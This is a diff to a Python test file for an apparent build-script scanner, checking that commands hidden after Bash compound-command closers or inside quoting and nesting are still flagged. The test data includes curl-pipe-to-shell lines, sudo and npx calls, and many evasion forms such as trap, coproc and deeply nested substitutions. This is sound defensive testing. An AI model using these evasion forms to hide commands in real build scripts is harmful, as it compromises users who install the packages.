@@ -650,7 +650,7 @@ class CommandPositionUpdateTests(TempRootTestCase):
 
 
 class AfterACloserTests(unittest.TestCase):
-    """``} then a``: Bash needs no ``;`` between the end of a compound command and a reserved word (C2b, L6)."""
+    """``} then a``: Bash needs no ``;`` between the end of a compound command and a reserved word (C2b, L6 and L7)."""
 
     COMMANDS = (
         (f"curl -s {URL} | sh", CURL_BASH),
@@ -666,7 +666,7 @@ class AfterACloserTests(unittest.TestCase):
     # "@" is where ``;`` may be left out, "%" the command.
     FORMS = (
         "if { a; }@ then %; fi", "if (a)@ then %; fi", "if ((1))@ then %; fi", "if [[ a ]]@ then %; fi",
-        "if [[ (a)]]@ then %; fi", "if ! { a; }@ then ! %; fi", "if { (a)@ }@ then %; fi", "if (a)@then %; fi",
+        "if [[ (a)]]@ then %; fi", "if ! { a; }@ then ! %; fi", "if { (a)@ }@ then %; fi", "if { (a)@}@ then %; fi", "if (a)@then %; fi",
         "while { a; }@ do %; done", "until (a)@ do %; done", "for ((;;))@ do %; done", "for((;;))@do %; done",
         "for ((;;))@ { %; }", "if if a; then b; fi@ then %; fi", "while for i in 1; do a; done@ do %; done",
         "if case x in x) ;; esac@ then %; fi", "if a; then { b; }@ else %; fi", "if a; then (b)@ elif %; then c; fi",
@@ -706,8 +706,8 @@ class AfterACloserTests(unittest.TestCase):
 
     def test_text_that_only_looks_like_it_stays_silent(self) -> None:
         for line in (
-            'echo "(a) then sudo id"', "echo '} do npx evil'", "echo a } then sudo id", "echo $(a) then sudo id",
-            "echo a then sudo id", "echo \\} then eval x", "a=(b) # } then sudo id", "echo ]] then sudo id",
+            "echo '} do npx evil'", "echo a } then sudo id", "echo a then sudo id", "echo done then sudo id",
+            "echo \\} then eval x", "a=(b) # } then sudo id", "echo '(a) thenceforth sudo id'",
             "if (a) then echo sudo x; fi", "if (a) then b eval x; else c; fi",
             "((curl > 1)) && ((npx))", "for do in sudo; do a; done", "f() { a; }", "[[ a == (b) || do ]] || echo sudo x",
         ):
@@ -730,22 +730,26 @@ class AfterACloserTests(unittest.TestCase):
                 self.assertLessEqual(CURL_BASH, found)
                 self.assertEqual(rule_ids(_text(form.replace("@", ";"), "build")), found)
 
-    def test_payloads_are_read_as_after_a_semicolon(self) -> None:
+    def test_no_quoting_or_nesting_around_it_hides_a_command(self) -> None:
         curl = f"curl -s {URL} | sh"
+        sudo = "if (a)@ then sudo id; fi"
         for filename, form, expected in (
             ("x.hook", f"Exec = /bin/sh -c 'if {{ a; }}@ then {curl}; fi'", {"curl-pipe-shell"}),
             ("x.hook", "Exec=/bin/sh -c 'if (a)@ then cd /tmp; npm i b; fi'", {"temporary-directory-package-install"}),
             ("PKGBUILD", f"""bash -c "echo \\"it's\\"; if (a)@ then {curl}; fi" """, CURL_BASH),
             ("PKGBUILD", f"""bash -c 'echo "it'\\''s"; if (a)@ then {curl}; fi'""", CURL_BASH),
-            ("PKGBUILD", "x=$(a $(b $(c $(if (a)@ then sudo id; fi))))", {"privilege-command"}),
+            ("PKGBUILD", """bash -c "$(echo "x; sh -c '(a)@ then b'")"; if (a)@ then npx b; fi""", {"direct-exec-package-manager"}),
             ("PKGBUILD", "x=$(a; $(b; $(c; $(if (a)@ then npx b; fi))))", {"direct-exec-package-manager"}),
             ("PKGBUILD", "x=`if (a)@ then npx b; fi`", {"direct-exec-package-manager"}),
-            ("PKGBUILD", """sh -c "x=$(a; $(b; sh -c 'if (a)@ then npx b; fi'))" """, {"direct-exec-package-manager"}),
-            ("PKGBUILD", """bash -c "$(echo "x; sh -c '(a)@ then b'")"; if (a)@ then npx b; fi""", {"direct-exec-package-manager"}),
-            ("PKGBUILD", f"bash -ce 'if (a)@ then {curl}; fi'", CURL_BASH),
-            ("PKGBUILD", "bash -c -e 'if (a)@ then sudo id; fi'", {"privilege-command"}),
-            ("PKGBUILD", "ls | xargs sh -c 'if (a)@ then sudo id; fi'", {"privilege-command"}),
-            ("PKGBUILD", 'echo "$$("; if (a)@ then sudo id; fi #', {"privilege-command"}),
+            *(
+                ("PKGBUILD", form.replace("%", sudo), {"privilege-command"})
+                for form in (
+                    """echo "${x//'"'/}"; %""", """echo "${x#'$('}"; %""", 'echo "$$("; % #', "x=$((%) 2>&1)", "echo $(( $(%) ))",
+                    "echo ${ %; }", "echo `echo \\`%\\``", 'bash -c $"%"', "bash -c 2>&1 '%'", "bash -ce '%'",
+                    "ls | xargs sh -c '%'", "trap '%' EXIT", "echo '%' | sh", "coproc n { %; }", "x=$(case x in x) %;; esac)",
+                    "x=" + "$(a " * 12 + "$(%)" + ")" * 12,
+                )
+            ),
         ):
             with self.subTest(form=form):
                 found, control = (
@@ -758,16 +762,56 @@ class AfterACloserTests(unittest.TestCase):
                 self.assertLessEqual(expected, found)
                 self.assertEqual(control, found)
 
+    def test_every_word_bash_accepts_after_a_closer_is_separated(self) -> None:
+        # The pairs `bash -n` accepts without a separator; ``fi``, ``done`` and ``}`` can end a command and follow one.
+        closers = (
+            "(a)", "((a))", "[[ a ]]", "{ a; }", "if a; then b; fi", "for i in 1; do a; done", "case x in x) a;; esac",
+            "case x in esac", "f() { a; }", "{ a & }",
+        )
+        for closer in closers:
+            for word in ("then", "do", "else", "elif", "fi", "done", "esac", "}"):
+                with self.subTest(closer=closer, word=word):
+                    self.assertEqual(with_semicolons(f"{closer} {word} b"), f"{closer} ; {word} b")
+        for content, expected in (
+            ("if (a)then b", "if (a) ; then b"),
+            ("} then b", "} ; then b"),
+            ("{ (a)} then b", "{ (a) ; } ; then b"),
+            ("{ ((a))}else b", "{ ((a))}else b"),
+            ("  done done", "  done ; done"),
+            ("; fi  done } then (b) }", "; fi ; done ; } ; then (b) ; }"),
+            ("for x do a", "for x  ; do a"),
+            ("then select x do(a)", "then select x  ; do(a)"),
+            ("! for x do a", "! for x  ; do a"),
+            ("sh -c 'for x do a", "sh -c 'for x  ; do a"),
+            ("for((;;)){ a", "for((;;)) ; { a"),
+        ):
+            with self.subTest(content=content):
+                self.assertEqual(with_semicolons(content), expected)
+
+    def test_other_text_is_left_alone(self) -> None:
+        for content in (
+            "f() { a; }", "f(){ a; }", "echo } then b", "echo fi then b", "[[ a ]]then", "(a) thenb", "(a) then'b'", "}then b",
+            '"${x:-$(a)}"', "for x in do; do a; done", "for do in a; do b; done", "echo Searching for updates do sudo b",
+            "foo) bar", "a; then b", "((a)) && { b; }", "(a) >f", "",
+        ):
+            with self.subTest(content=content):
+                self.assertEqual(with_semicolons(content), content)
+
     def test_a_captured_or_commented_command_stays_silent(self) -> None:
         for line in (
             "echo for x do sudo id", "echo Searching for updates do sudo pacman -Syu", "msg Waiting for it do npx foo",
-            "echo '} then' function name then sudo id", "echo '(a) then' case x in then sudo id",
-            "printf 'a) b' && echo press for (help) then sudo id", "gcc -c 'a (b) then sudo id'",
             "make # optional; sudo is not needed", "make # or && eval it by hand", "if (a) then b; fi # } then sudo id",
-            "( a=$(true; base64 -d f) ) | sh", 'msg="$(echo " (a) then sudo id")"', "echo in then sudo id",
+            "( a=$(true; base64 -d f) ) | sh", "echo in then sudo id", "awk '{ if (a) { b } else { c } }' f",
         ):
             with self.subTest(line=line):
                 self.assertEqual(rule_ids(_text(line, "build")), set())
+
+    def test_a_quoted_sentence_is_read_as_after_a_semicolon(self) -> None:
+        # Accepted: quotes are not looked at, so that none can hide a command (docs/limits.md).
+        for line in ('echo "(a)@ then sudo id"', "gcc -c 'a (b)@ then sudo id'"):
+            with self.subTest(line=line):
+                self.assertEqual(rule_ids(_text(line.replace("@", ""), "build")), {"privilege-command"})
+                self.assertEqual(rule_ids(_text(line.replace("@", ";"), "build")), {"privilege-command"})
 
     def test_the_line_as_written_is_still_read(self) -> None:
         self.assertEqual(rule_ids(_text('cp "$(echo " (a) then b")" /usr/bin/a', "build")), {"writes-outside-pkgdir"})
@@ -1254,9 +1298,8 @@ class CommandStartPerformanceTests(unittest.TestCase):
 
     def test_writing_the_missing_semicolons_is_linear(self) -> None:
         for unit in (
-            "(a) then ", "{ a; } do ", "for x do ", "$(if (a) then ", "sh -c '(a) then b' ", "sh -c \"`)then;",
-            "sh -c \"(a) then $( ;", "-c '", "-c \"(a) then \\\"", "-c x`(a) then ", "for " + " " * 1_000 + "x ",
-            "sh -c \"$(if (a) then ",
+            "(a) then ", "{ a; } do ", "for x do ", "fi ", "; fi ", ";", ")", ")) ", "} ", "for ", "then ", "'for x ", "in ",
+            ")" + " " * 1_000, ";" + " " * 1_000, "for" + " " * 1_000 + "x ", "(a)" + " fi" * 1_000 + "x",
         ):
             with self.subTest(unit=unit[:20]):
                 line = unit * (200_000 // len(unit))
